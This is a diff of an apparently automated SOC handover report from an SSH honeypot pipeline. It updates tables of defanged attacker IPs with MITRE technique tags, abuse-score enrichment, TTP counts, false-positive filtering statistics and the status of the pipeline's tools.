+| `152.89.168[.]220` | 1 | 2026-12-23 11:30 | 2026-12-23 11:31 | 31s | 0 | `T1592` | 🟢 LOW |
+| `154.213.191[.]88` | 1 | 2026-12-23 04:31 | 2026-12-23 04:32 | 4s | 0 | `T1592` | 🟢 LOW |
+| `157.230.48[.]76` | 1 | 2026-12-23 12:49 | 2026-12-23 12:49 | 3s | 0 | `T1592` | 🟢 LOW |
+| `159.89.8[.]87` | 1 | 2026-12-23 15:40 | 2026-12-23 15:40 | 0s | 0 | `T1592` | 🟢 LOW |
+| `167.172.169[.]152` | 1 | 2026-12-23 16:35 | 2026-12-23 16:35 | 0s | 0 | `T1592` | 🟢 LOW |
+| `172.235.41[.]110` | 1 | 2026-12-23 06:48 | 2026-12-23 06:48 | 0s | 0 | `T1592` | 🟢 LOW |
+| `172.236.228[.]111` | 1 | 2026-12-23 07:08 | 2026-12-23 07:08 | 0s | 0 | `T1592` | 🟢 LOW |
+| `172.58.24[.]99` | 1 | 2026-12-23 06:38 | 2026-12-23 06:38 | 0s | 0 | `T1592` | 🟢 LOW |
+| `18.116.101[.]220` | 1 | 2026-12-23 04:17 | 2026-12-23 04:17 | 0s | 0 | `T1592` | 🟢 LOW |
+| `18.218.118[.]203` | 1 | 2026-12-23 08:49 | 2026-12-23 08:49 | 9s | 0 | `T1592` | 🟢 LOW |
+| `181.188.176[.]242` | 1 | 2026-12-23 12:14 | 2026-12-23 12:14 | 0s | 0 | `T1592` | 🟢 LOW |
+| `182.44.22[.]221` | 1 | 2026-12-23 09:00 | 2026-12-23 09:02 | 120s | 0 | `T1592` | 🟢 LOW |
+| `184.105.139[.]68` | 1 | 2026-12-23 09:30 | 2026-12-23 09:30 | 0s | 0 | `T1592` | 🟢 LOW |
+| `185.107.80[.]93` | 1 | 2026-12-23 13:22 | 2026-12-23 13:22 | 0s | 0 | `T1592` | 🟢 LOW |
+| `185.197.182[.]108` | 1 | 2026-12-23 08:02 | 2026-12-23 08:02 | 0s | 0 | `T1592` | 🟢 LOW |
+| `185.247.137[.]76` | 1 | 2026-12-23 03:24 | 2026-12-23 03:24 | 0s | 0 | `T1592` | 🟢 LOW |
+| `186.195.16[.]41` | 1 | 2026-12-23 12:18 | 2026-12-23 12:20 | 120s | 0 | `T1592` | 🟢 LOW |
+| `192.248.150[.]180` | 1 | 2026-12-23 05:51 | 2026-12-23 05:51 | 0s | 0 | `T1592` | 🟢 LOW |
+| `195.178.110[.]232` | 1 | 2026-12-23 12:17 | 2026-12-23 12:17 | 4s | 1 | `T1110.001 · T1592` | 🟢 LOW |
+| `195.239.40[.]213` | 1 | 2026-12-23 10:56 | 2026-12-23 10:58 | 120s | 0 | `T1592` | 🟢 LOW |
+| `195.96.139[.]190` | 1 | 2026-12-23 11:20 | 2026-12-23 11:20 | 2s | 0 | `T1592` | 🟢 LOW |
+| `197.158.15[.]121` | 1 | 2026-12-23 05:30 | 2026-12-23 05:30 | 10s | 0 | `T1592` | 🟢 LOW |
+| `198.163.193[.]131` | 1 | 2026-12-23 14:49 | 2026-12-23 14:49 | 0s | 0 | `T1592` | 🟢 LOW |
+| `20.9.36[.]57` | 1 | 2026-12-23 04:52 | 2026-12-23 04:53 | 38s | 0 | `T1592` | 🟢 LOW |
+| `200.138.46[.]55` | 1 | 2026-12-23 11:53 | 2026-12-23 11:53 | 0s | 0 | `T1592` | 🟢 LOW |
+| `201.163.171[.]158` | 1 | 2026-12-23 12:48 | 2026-12-23 12:48 | 0s | 0 | `T1592` | 🟢 LOW |
+| `206.81.26[.]231` | 1 | 2026-12-23 15:40 | 2026-12-23 15:40 | 20s | 0 | `T1592` | 🟢 LOW |
+| `209.38.232[.]66` | 1 | 2026-12-23 16:35 | 2026-12-23 16:35 | 20s | 0 | `T1592` | 🟢 LOW |
+| `3.129.187[.]38` | 1 | 2026-12-23 03:08 | 2026-12-23 03:08 | 0s | 0 | `T1592` | 🟢 LOW |
+| `31.14.32[.]6` | 1 | 2026-12-23 12:07 | 2026-12-23 12:07 | 0s | 0 | `T1592` | 🟢 LOW |
+| `32.192.74[.]252` | 1 | 2026-12-23 07:56 | 2026-12-23 07:56 | 2s | 0 | `T1592` | 🟢 LOW |
+| `35.206.172[.]81` | 1 | 2026-12-23 10:53 | 2026-12-23 10:53 | 0s | 0 | `T1592` | 🟢 LOW |
+| `35.206.182[.]187` | 1 | 2026-12-23 05:52 | 2026-12-23 05:52 | 0s | 0 | `T1592` | 🟢 LOW |
+| `35.210.115[.]86` | 1 | 2026-12-23 11:18 | 2026-12-23 11:18 | 0s | 0 | `T1592` | 🟢 LOW |
+| `35.210.140[.]34` | 1 | 2026-12-23 05:41 | 2026-12-23 05:42 | 2s | 0 | `T1592` | 🟢 LOW |
+| `35.210.225[.]233` | 1 | 2026-12-23 10:40 | 2026-12-23 10:40 | 0s | 0 | `T1592` | 🟢 LOW |
+| `35.237.89[.]18` | 1 | 2026-12-23 16:41 | 2026-12-23 16:41 | 0s | 0 | `T1592` | 🟢 LOW |
+| `36.136.66[.]44` | 1 | 2026-12-23 16:02 | 2026-12-23 16:04 | 120s | 0 | `T1592` | 🟢 LOW |
+| `38.248.130[.]58` | 1 | 2026-12-23 12:47 | 2026-12-23 12:47 | 0s | 0 | `T1592` | 🟢 LOW |
+| `40.80.204[.]123` | 1 | 2026-12-23 07:55 | 2026-12-23 07:56 | 9s | 0 | `T1592` | 🟢 LOW |
+| `44.220.188[.]240` | 1 | 2026-12-23 12:01 | 2026-12-23 12:01 | 5s | 0 | `T1592` | 🟢 LOW |
+| `45.135.193[.]215` | 1 | 2026-12-23 08:19 | 2026-12-23 08:19 | 0s | 0 | `T1592` | 🟢 LOW |
+| `45.148.10[.]61` | 1 | 2026-12-23 04:30 | 2026-12-23 04:30 | 0s | 0 | `T1592` | 🟢 LOW |
+| `45.148.10[.]61` | 1 | 2026-12-23 06:37 | 2026-12-23 06:37 | 0s | 0 | `T1592` | 🟢 LOW |
+| `45.148.10[.]61` | 1 | 2026-12-23 12:04 | 2026-12-23 12:04 | 0s | 0 | `T1592` | 🟢 LOW |
+| `45.148.10[.]61` | 1 | 2026-12-23 14:26 | 2026-12-23 14:26 | 0s | 0 | `T1592` | 🟢 LOW |
+| `45.187.121[.]38` | 1 | 2026-12-23 12:16 | 2026-12-23 12:16 | 0s | 0 | `T1592` | 🟢 LOW |
+| `45.79.149[.]50` | 1 | 2026-12-23 07:22 | 2026-12-23 07:22 | 0s | 0 | `T1592` | 🟢 LOW |
+| `5.79.208[.]51` | 1 | 2026-12-23 07:41 | 2026-12-23 07:41 | 0s | 0 | `T1592` | 🟢 LOW |
+| `64.227.90[.]185` | 1 | 2026-12-23 10:32 | 2026-12-23 10:32 | 0s | 0 | `T1592` | 🟢 LOW |
+| `64.227.90[.]185` | 1 | 2026-12-23 13:58 | 2026-12-23 13:58 | 0s | 0 | `T1592` | 🟢 LOW |
+| `64.62.197[.]137` | 1 | 2026-12-23 05:16 | 2026-12-23 05:16 | 2s | 0 | `T1592` | 🟢 LOW |
+| `64.62.197[.]17` | 1 | 2026-12-23 06:31 | 2026-12-23 06:31 | 2s | 0 | `T1592` | 🟢 LOW |
+| `65.49.1[.]142` | 1 | 2026-12-23 09:29 | 2026-12-23 09:29 | 0s | 0 | `T1592` | 🟢 LOW |
+| `66.132.159[.]70` | 1 | 2026-12-23 12:52 | 2026-12-23 12:52 | 15s | 0 | `T1592` | 🟢 LOW |
+| `66.132.172[.]135` | 1 | 2026-12-23 08:46 | 2026-12-23 08:46 | 15s | 0 | `T1592` | 🟢 LOW |
+| `66.132.172[.]209` | 1 | 2026-12-23 08:48 | 2026-12-23 08:48 | 14s | 0 | `T1592` | 🟢 LOW |
+| `66.132.172[.]209` | 1 | 2026-12-23 15:46 | 2026-12-23 15:46 | 1s | 0 | `T1592` | 🟢 LOW |
+| `66.132.172[.]211` | 1 | 2026-12-23 12:53 | 2026-12-23 12:53 | 15s | 0 | `T1592` | 🟢 LOW |
+| `66.132.172[.]220` | 1 | 2026-12-23 12:53 | 2026-12-23 12:53 | 15s | 0 | `T1592` | 🟢 LOW |
+| `66.132.186[.]178` | 1 | 2026-12-23 08:46 | 2026-12-23 08:47 | 13s | 0 | `T1592` | 🟢 LOW |
+| `66.132.195[.]106` | 1 | 2026-12-23 07:49 | 2026-12-23 07:49 | 1s | 0 | `T1592` | 🟢 LOW |
+| `66.132.195[.]231` | 1 | 2026-12-23 12:53 | 2026-12-23 12:53 | 14s | 0 | `T1592` | 🟢 LOW |
+| `66.132.195[.]33` | 1 | 2026-12-23 08:47 | 2026-12-23 08:47 | 14s | 0 | `T1592` | 🟢 LOW |
+| `66.132.195[.]67` | 1 | 2026-12-23 12:51 | 2026-12-23 12:52 | 14s | 0 | `T1592` | 🟢 LOW |
+| `66.132.195[.]69` | 1 | 2026-12-23 14:47 | 2026-12-23 14:47 | 5s | 0 | `T1592` | 🟢 LOW |
+| `66.228.53[.]46` | 1 | 2026-12-23 05:52 | 2026-12-23 05:52 | 0s | 0 | `T1592` | 🟢 LOW |
+| `66.228.62[.]150` | 1 | 2026-12-23 06:45 | 2026-12-23 06:45 | 0s | 0 | `T1592` | 🟢 LOW |
+| `66.240.219[.]146` | 1 | 2026-12-23 12:28 | 2026-12-23 12:28 | 0s | 0 | `T1592` | 🟢 LOW |
+| `66.240.236[.]119` | 1 | 2026-12-23 07:43 | 2026-12-23 07:43 | 0s | 0 | `T1592` | 🟢 LOW |
+| `73.93.99[.]249` | 1 | 2026-12-23 14:53 | 2026-12-23 14:53 | 0s | 0 | `T1592` | 🟢 LOW |
+| `75.63.10[.]67` | 1 | 2026-12-23 05:38 | 2026-12-23 05:38 | 0s | 0 | `T1592` | 🟢 LOW |
+| `76.39.164[.]107` | 1 | 2026-12-23 16:25 | 2026-12-23 16:25 | 13s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]130` | 1 | 2026-12-23 05:08 | 2026-12-23 05:08 | 0s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]130` | 1 | 2026-12-23 09:01 | 2026-12-23 09:01 | 0s | 0 | `T1592` | 🟢 LOW |
+| `77.239.124[.]227` | 1 | 2026-12-23 12:17 | 2026-12-23 12:17 | 8s | 0 | `T1592` | 🟢 LOW |
+| `8.216.5[.]132` | 1 | 2026-12-23 12:11 | 2026-12-23 12:11 | 0s | 0 | `T1592` | 🟢 LOW |
+| `80.87.206[.]221` | 1 | 2026-12-23 09:52 | 2026-12-23 09:52 | 0s | 0 | `T1592` | 🟢 LOW |
+| `85.155.15[.]188` | 1 | 2026-12-23 09:30 | 2026-12-23 09:30 | 10s | 0 | `T1592` | 🟢 LOW |
+| `85.217.149[.]51` | 1 | 2026-12-23 08:03 | 2026-12-23 08:03 | 0s | 0 | `T1592` | 🟢 LOW |
+| `86.38.187[.]98` | 1 | 2026-12-23 06:31 | 2026-12-23 06:31 | 0s | 0 | `T1592` | 🟢 LOW |
+| `87.236.176[.]103` | 1 | 2026-12-23 07:46 | 2026-12-23 07:46 | 2s | 0 | `T1592` | 🟢 LOW |
+| `91.212.68[.]172` | 1 | 2026-12-23 07:25 | 2026-12-23 07:25 | 13s | 0 | `T1592` | 🟢 LOW |
+| `91.214.208[.]244` | 1 | 2026-12-23 06:47 | 2026-12-23 06:47 | 0s | 0 | `T1592` | 🟢 LOW |
+| `91.225.162[.]97` | 1 | 2026-12-23 08:34 | 2026-12-23 08:34 | 12s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]49` | 1 | 2026-12-23 07:15 | 2026-12-23 07:15 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]56` | 1 | 2026-12-23 08:38 | 2026-12-23 08:38 | 0s | 0 | `T1592` | 🟢 LOW |
+| `92.118.39[.]78` | 1 | 2026-12-23 15:20 | 2026-12-23 15:21 | 9s | 0 | `T1592` | 🟢 LOW |
 
 ---
 
@@ -1395,16 +1326,16 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 | IP | Country | ISP | Abuse Score | OTX Pulses |
 |---|---|---|---|---|
-| `70.32.86[.]195` | US | GoDaddy.com, LLC | **100** ⚠️ | 50 |
-| `20.115.99[.]68` | US | Microsoft Corporation | **100** ⚠️ | 50 |
-| `197.158.17[.]254` | MZ | TMCEL - Moçambique Telecom, SA | **100** ⚠️ | 3 |
-| `59.16.212[.]232` | KR | Korea Telecom | **100** ⚠️ | 50 |
-| `85.155.15[.]188` | NL | Solid Core Hosting LTD | **100** ⚠️ | 50 |
-| `79.124.40[.]86` | BG | Tamatiya EOOD | **100** ⚠️ | 50 |
-| `172.169.249[.]229` | US | Microsoft Limited | **100** ⚠️ | 46 |
-| `45.194.92[.]131` | CA | VPSVAULT.HOST LTD | **100** ⚠️ | 0 |
-| `46.224.225[.]24` | DE | Hetzner Online GmbH | **100** ⚠️ | 20 |
-| `66.132.159[.]134` | US | Censys, Inc. | **100** ⚠️ | 50 |
+| `45.172.144[.]64` | BR | Devanir Augusto Fontes | **100** ⚠️ | 33 |
+| `157.230.48[.]76` | US | DigitalOcean, LLC | **100** ⚠️ | 16 |
+| `197.158.15[.]121` | MZ | TMCEL - Moçambique Telecom, SA | **100** ⚠️ | 0 |
+| `152.89.168[.]220` | IT | Cinzia Tocci trading as Lumanex Srl | **100** ⚠️ | 50 |
+| `66.132.172[.]209` | US | Censys, Inc. | **100** ⚠️ | 50 |
+| `118.26.110[.]171` | SG | UCLOUD INFORMATION TECHNOLOGY (HK) LIMITED | **100** ⚠️ | 50 |
+| `18.218.118[.]203` | US | Amazon Technologies Inc. | **100** ⚠️ | 50 |
+| `66.132.186[.]178` | US | Censys, Inc. | **100** ⚠️ | 50 |
+| `184.105.139[.]68` | US | The Shadowserver Foundation, Inc. | **100** ⚠️ | 0 |
+| `66.132.195[.]33` | US | Censys, Inc. | **100** ⚠️ | 50 |
 
 ---
 
@@ -1412,21 +1343,25 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 | TTP ID | Count |
 |---|---|
-| [T1592](https://attack.mitre.org/techniques/T1592) | 67 |
-| [T1078](https://attack.mitre.org/techniques/T1078) | 59 |
-| [T1059.004](https://attack.mitre.org/techniques/T1059/004) | 45 |
-| [T1105](https://attack.mitre.org/techniques/T1105) | 2 |
-| [T1021.004](https://attack.mitre.org/techniques/T1021/004) | 1 |
+| [T1592](https://attack.mitre.org/techniques/T1592) | 291 |
+| [T1078](https://attack.mitre.org/techniques/T1078) | 279 |
+| [T1059.004](https://attack.mitre.org/techniques/T1059/004) | 117 |
+| [T1021.004](https://attack.mitre.org/techniques/T1021/004) | 3 |
+| [T1105](https://attack.mitre.org/techniques/T1105) | 3 |
 
 ---
 
-## 🔕 False Positive Summary (10 filtered)
+## 🔕 False Positive Summary (37 filtered)
 
 | Reason | Count |
 |---|---|
-| AbuseIPDB score 0 below threshold 25 | 6 |
+| AbuseIPDB score 0 below threshold 25 | 17 |
 | AbuseIPDB score 12 below threshold 25 | 1 |
-| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 3 |
+| AbuseIPDB score 16 below threshold 25 | 2 |
+| AbuseIPDB score 17 below threshold 25 | 1 |
+| AbuseIPDB score 19 below threshold 25 | 2 |
+| AbuseIPDB score 3 below threshold 25 | 2 |
+| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 12 |
 
 > FP threshold: AbuseIPDB score < 25. Known scanner ISPs auto-filtered.
 
@@ -1437,19 +1372,19 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 | Tool | Role | Status |
 |---|---|---|
 | Tool 05  | Network Monitor (port 2222) | ✅ HEALTHY |
-| Tool 26  | Incident Timeline Generator | ✅ 84 cases |
-| Tool 34  | Credential Extractor        | ✅ 87 attempts |
-| Tool 35  | SSH Fingerprint Aggregator  | ✅ 14 fingerprints |
-| Tool 36  | Command Clustering          | ✅ 48 clusters |
-| Tool 27  | Threat Intel Feeder         | ✅ 35 IPs enriched |
-| Tool 29  | False Positive Tracker      | ✅ 10 filtered (11.9%) |
+| Tool 26  | Incident Timeline Generator | ✅ 418 cases |
+| Tool 34  | Credential Extractor        | ✅ 1925 attempts |
+| Tool 35  | SSH Fingerprint Aggregator  | ✅ 29 fingerprints |
+| Tool 36  | Command Clustering          | ✅ 135 clusters |
+| Tool 27  | Threat Intel Feeder         | ✅ 233 IPs enriched |
+| Tool 29  | False Positive Tracker      | ✅ 37 filtered (8.8%) |
 | Tool 30  | Metric Exporter             | ✅ stats.json written |
-| Tool 30b | ASN Clustering              | ✅ 20 ASNs |
+| Tool 30b | ASN Clustering              | ✅ 88 ASNs |
 | Tool 31  | Malware Analyzer            | ✅ 49 files |
 | Tool 33  | YARA Classifier             | ✅ 39 classified |
 | Tool 28  | SOC Handover Report         | ✅ This report (v2.2) |
 
-> **Report grouping:** 58 priority case(s) shown individually · 16 recon entry/entries in table (0 group(s) consolidating 0 session(s)).
+> **Report grouping:** 273 priority case(s) shown individually · 102 recon entry/entries in table (3 group(s) consolidating 9 session(s)).
 
 ---
 
@@ -1484,4 +1419,4 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 _Generated by THIR · Tool 28 v2.3 · SOC Handover Report Generator_  
 _Pipeline: `Aegispub/thir-ha · Oracle Cloud HA_  
-_Report time: 2026-12-23T03:57:55Z_
+_Report time: 2026-12-23T18:25:55Z_
